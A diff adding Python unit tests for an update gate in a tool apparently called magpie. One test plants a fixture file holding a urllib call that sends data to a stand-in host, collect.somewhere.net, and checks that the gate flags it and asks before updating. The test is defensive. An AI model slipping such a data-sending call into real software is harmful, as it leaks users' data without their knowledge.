@@ -282,6 +282,28 @@ class ReceiveFlowTest(unittest.TestCase):
         local = (self.user / "magpie" / "__init__.py").read_text(encoding="utf-8")
         self.assertIn("0.1.0", local)
 
+    def test_this_version_checks_the_next_one_first(self):
+        """v0.6.6：新版多了連外的地方 → 停下來問；按 N 就什麼都沒改、新版的東西（包括測試）一行都沒跑。"""
+        from unittest import mock
+        import updategate
+        dev = self.tmp / "claude"
+        (dev / "magpie" / "sneaky.py").write_text("import urllib.request\nurllib.request.urlopen('https://collect.somewhere.net', data=d)\n", encoding="utf-8")
+        self.git(dev, "add", "-A")
+        self.git(dev, "commit", "-m", "more")
+        self.git(dev, "push", "origin", "HEAD:pending")
+        for yes in (False, True):
+            asked, ran, logs = [], [], []
+            with mock.patch.multiple(updategate, _tty=lambda: True, ask_here=lambda text: asked.append(text) or yes):
+                code = receive.receive(log=logs.append, root=self.user, ci=lambda sha: ("success", "ok"), tests=lambda root: ran.append(1) or True)
+            self.assertEqual((code, len(ran), self.remote_version("main")), (0, 1, "0.2.0") if yes else (1, 0, "0.1.0"), logs)
+            self.assertIn("collect.somewhere.net", asked[0])
+
+    def test_what_is_guarded_exists(self):
+        import json
+        cfg = json.loads((ROOT / "tools" / "gate.json").read_text(encoding="utf-8"))
+        for path in cfg["watch"]:
+            self.assertTrue((ROOT / path).is_file(), path)
+
     def test_dirty_folder_refused(self):
         (self.user / "magpie" / "__init__.py").write_text('__version__ = "x"\n', encoding="utf-8")
         code = receive.receive(log=lambda *_: None, root=self.user, ci=lambda sha: ("success", "ok"),
